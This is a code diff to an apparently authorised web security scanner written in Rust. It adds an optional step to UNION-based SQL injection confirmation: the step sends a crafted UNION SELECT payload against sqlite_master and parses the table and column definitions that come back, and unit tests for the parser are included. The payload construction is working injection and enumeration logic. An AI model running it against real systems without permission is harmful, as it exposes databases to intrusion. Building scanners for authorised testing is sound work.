@@ -36,7 +36,28 @@ pub struct SqlUnionRequest {
     pub parameter: Option<String>,
     #[serde(default)]
     pub max_probes: Option<usize>,
+    /// After a confirmation, read the table definitions from the database catalog with one
+    /// more request. SQLite's `sqlite_master` is the only catalog understood so far.
+    #[serde(default)]
+    pub read_schema: bool,
     pub attribution: ActorAttribution,
+}
+
+/// One table read from the database catalog through the confirmed UNION SELECT.
+#[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Eq)]
+pub struct SqlUnionTable {
+    pub name: String,
+    pub columns: Vec<String>,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Eq)]
+pub struct SqlUnionSchema {
+    /// The catalog that answered, for example `sqlite_master`.
+    pub source: String,
+    pub exchange_id: String,
+    pub tables: Vec<SqlUnionTable>,
+    /// More tables were returned than are listed here.
+    pub truncated: bool,
 }
 
 #[derive(Debug, Clone, Serialize, Deserialize, PartialEq, Eq)]
@@ -72,6 +93,12 @@ pub struct SqlUnionReport {
     /// The exchange that returned the second set of markers.
     pub example_exchange_id: Option<String>,
     pub probe_exchange_ids: Vec<String>,
+    /// Present only when `read_schema` was requested and the catalog came back.
+    #[serde(default)]
+    pub schema: Option<SqlUnionSchema>,
+    /// Why a requested schema read produced nothing.
+    #[serde(default)]
+    pub schema_note: Option<String>,
     pub finding: Option<FindingRecord>,
 }
 
@@ -94,6 +121,75 @@ fn tag() -> String {
     let id = new_id().replace('-', "");
     let letter = (b'g' + id.as_bytes()[0] % 20) as char;
     format!("{letter}{}", &id[1..3])
+}
+
+const MAX_SCHEMA_TABLES: usize = 100;
+const MAX_SCHEMA_COLUMNS: usize = 60;
+
+/// Five random letters that cannot be mistaken for hex or decimal data.
+fn delimiter() -> String {
+    new_id().bytes().filter(u8::is_ascii_hexdigit).take(5)
+        .map(|byte| (b'g' + (byte.to_ascii_lowercase() % 20)) as char).collect()
+}
+
+/// Column names of a `CREATE TABLE` statement; table constraints are skipped.
+pub(crate) fn table_columns(definition: &str) -> Vec<String> {
+    let (Some(open), Some(close)) = (definition.find('('), definition.rfind(')')) else { return Vec::new() };
+    if close <= open { return Vec::new(); }
+    let mut columns = Vec::new();
+    let mut depth = 0usize;
+    let mut piece = String::new();
+    let mut quoted = false;
+    for ch in definition[open + 1..close].chars().chain(std::iter::once(',')) {
+        match ch {
+            '\'' => { quoted = !quoted; piece.push(ch); }
+            _ if quoted => piece.push(ch),
+            '(' => { depth += 1; piece.push(ch); }
+            ')' => { depth = depth.saturating_sub(1); piece.push(ch); }
+            ',' if depth == 0 => {
+                let first = piece.split_whitespace().next().unwrap_or("");
+                let name = first.trim_matches(|c| matches!(c, '`' | '"' | '\'' | '[' | ']'));
+                let constraint = ["PRIMARY", "UNIQUE", "FOREIGN", "CONSTRAINT", "CHECK"]
+                    .iter().any(|word| first.eq_ignore_ascii_case(word));
+                if !constraint && !name.is_empty() && name.len() <= 64
+                    && name.chars().all(|c| c.is_alphanumeric() || c == '_')
+                    && columns.len() < MAX_SCHEMA_COLUMNS {
+                    columns.push(name.to_string());
+                }
+                piece.clear();
+            }
+            _ => piece.push(ch),
+        }
+    }
+    columns
+}
+
+/// Tables found between the three delimiters in a response body.
+pub(crate) fn schema_tables(body: &str, [first, second, third]: [&str; 3]) -> (Vec<SqlUnionTable>, bool) {
+    let mut tables: Vec<SqlUnionTable> = Vec::new();
+    let mut truncated = false;
+    let mut rest = body;
+    while let Some(at) = rest.find(first) {
+        rest = &rest[at + first.len()..];
+        let Some(name_end) = rest.find(second) else { break };
+        let name = &rest[..name_end];
+        let after = &rest[name_end + second.len()..];
+        let Some(definition_end) = after.find(third) else { break };
+        let valid = !name.is_empty() && name.len() <= 128
+            && name.chars().all(|c| c.is_alphanumeric() || matches!(c, '_' | '-' | '.' | '$'));
+        if valid && definition_end <= 16 * 1024 && !tables.iter().any(|table| table.name == name) {
+            if tables.len() == MAX_SCHEMA_TABLES {
+                truncated = true;
+                break;
+            }
+            // A JSON response carries the statement with escaped quotes and line breaks.
+            let definition = after[..definition_end].replace("\\n", " ").replace("\\r", " ")
+                .replace("\\t", " ").replace("\\\"", "\"");
+            tables.push(SqlUnionTable { name: name.to_string(), columns: table_columns(&definition) });
+        }
+        rest = &after[definition_end + third.len()..];
+    }
+    (tables, truncated)
 }
 
 fn marker(tag: &str, column: usize) -> String {
@@ -200,6 +296,8 @@ pub async fn run_sql_union_confirmation(
         value_template: None,
         example_exchange_id: None,
         probe_exchange_ids: Vec::new(),
+        schema: None,
+        schema_note: None,
         finding: None,
     };
     if !base.summary.method.eq_ignore_ascii_case("GET") {
@@ -411,6 +509,48 @@ pub async fn run_sql_union_confirmation(
         report.reflected_columns = reflected.clone();
         report.value_template = Some(template.clone());
         report.example_exchange_id = Some(confirm.id.clone());
+        // Optional proof of reach: the catalog's table definitions through the same UNION.
+        let mut schema_evidence = String::new();
+        if req.read_schema {
+            if kind != Fill::Text {
+                report.schema_note = Some("the returned column(s) do not carry text".into());
+            } else if report.probes_sent >= max_probes {
+                report.schema_note = Some(format!("request budget of {max_probes} exhausted before the schema read"));
+            } else {
+                let marks = [delimiter(), delimiter(), delimiter()];
+                let carrier = reflected[0];
+                let columns: Vec<String> = (1..=count).map(|column| if column == carrier {
+                    format!("'{}'||name||'{}'||sql||'{}'", marks[0], marks[1], marks[2])
+                } else { rest(column) }).collect();
+                let value = format!("{head}{context} UNION SELECT {} FROM sqlite_master-- -", columns.join(","));
+                let raw = mutate_query_param(&base.req_raw, &param, &encode(&value));
+                match dispatcher.send(raw).await? {
+                    ProbeDispatch::Sent(outcome) => {
+                        report.probes_sent += 1;
+                        report.probe_exchange_ids.push(outcome.exchange.id.clone());
+                        let body = bounded_text_body(&outcome.raw_response).unwrap_or_default();
+                        let (tables, truncated) = if outcome.exchange.status_code == Some(baseline_status) && !echoes_payload(&body) {
+                            schema_tables(&body, [&marks[0], &marks[1], &marks[2]])
+                        } else { (Vec::new(), false) };
+                        if tables.is_empty() {
+                            report.schema_note = Some("the sqlite_master catalog was not returned; the database may not be SQLite or the value may be too long".into());
+                        } else {
+                            schema_evidence = format!(" Probe #{} ({}) read {} table definition(s) from sqlite_master.",
+                                outcome.exchange.sequence_num, outcome.exchange.id, tables.len());
+                            report.schema = Some(SqlUnionSchema { source: "sqlite_master".into(),
+                                exchange_id: outcome.exchange.id.clone(), tables, truncated });
+                        }
+                    }
+                    ProbeDispatch::Stopped { reason, outcome, .. } => {
+                        if let Some(outcome) = outcome {
+                            report.probes_sent += 1;
+                            report.probe_exchange_ids.push(outcome.exchange.id);
+                        }
+                        report.schema_note = Some(reason);
+                    }
+                }
+            }
+        }
         let columns = reflected.iter().map(usize::to_string).collect::<Vec<_>>().join(", ");
         let record = FindingRecord {
             id: new_id(), project_id: req.project_id.clone(),
@@ -422,7 +562,7 @@ pub async fn run_sql_union_confirmation(
                 base.summary.host, base.summary.port, base.summary.path,
             ),
             evidence: format!(
-                "Value template: {template} | returned column(s): {columns} of {count}. Baseline exchange #{} ({}). Probes #{} ({}) and #{} ({}) each returned their own random markers in column(s) {columns} with status {baseline_status}; the SQL text itself was not echoed and the first markers were absent from the second response.",
+                "Value template: {template} | returned column(s): {columns} of {count}. Baseline exchange #{} ({}). Probes #{} ({}) and #{} ({}) each returned their own random markers in column(s) {columns} with status {baseline_status}; the SQL text itself was not echoed and the first markers were absent from the second response.{schema_evidence}",
                 base.summary.sequence_num, base.summary.id, exchange.sequence_num, exchange.id, confirm.sequence_num, confirm.id,
             ),
             remediation: "Bind the value as a query parameter instead of concatenating it into SQL text.".into(),
@@ -470,5 +610,27 @@ mod tests {
         assert!((1000..10000).contains(&fresh.int));
         assert_eq!(first_valued_parameter("a=&q=x&z=1"), Some(("q".into(), "x".into())));
         assert_ne!(tag(), tag());
+    }
+
+    #[test]
+    fn schema_rows_are_read_between_delimiters_only() {
+        let marks = ["ghijk", "lmnop", "qrstu"];
+        let body = "[{\"a\":\"ghijkUserslmnopCREATE TABLE `Users` (`id` INTEGER PRIMARY KEY, \\\"email\\\" VARCHAR(255) DEFAULT 'a,b',\\n `total` DECIMAL(10,2), UNIQUE (email), FOREIGN KEY (x) REFERENCES y(z))qrstu\"},\
+            {\"a\":\"ghijkCardslmnopCREATE TABLE Cards (num)qrstu\"},{\"a\":\"ghijkUserslmnopCREATE TABLE Users (dup)qrstu\"},\
+            {\"a\":\"ghijkbad name!lmnopCREATE TABLE x (y)qrstu\"},{\"a\":\"ghijkTaillmnopCREATE TABLE cut (";
+        let (tables, truncated) = schema_tables(body, marks);
+        assert!(!truncated);
+        assert_eq!(tables, vec![
+            SqlUnionTable { name: "Users".into(), columns: vec!["id".into(), "email".into(), "total".into()] },
+            SqlUnionTable { name: "Cards".into(), columns: vec!["num".into()] },
+        ]);
+        assert!(schema_tables("no delimiters here", marks).0.is_empty());
+        assert!(schema_tables("ghijk only one lmnop", marks).0.is_empty());
+        assert!(table_columns("CREATE INDEX i ON t").is_empty());
+        let mark = delimiter();
+        assert!(mark.len() == 5 && mark.bytes().all(|byte| (b'g'..=b'z').contains(&byte)), "{mark}");
+        let many: String = (0..MAX_SCHEMA_TABLES + 3).map(|n| format!("ghijkt{n}lmnopCREATE TABLE t{n} (c)qrstu")).collect();
+        let (tables, truncated) = schema_tables(&many, marks);
+        assert!(truncated && tables.len() == MAX_SCHEMA_TABLES);
     }
 }
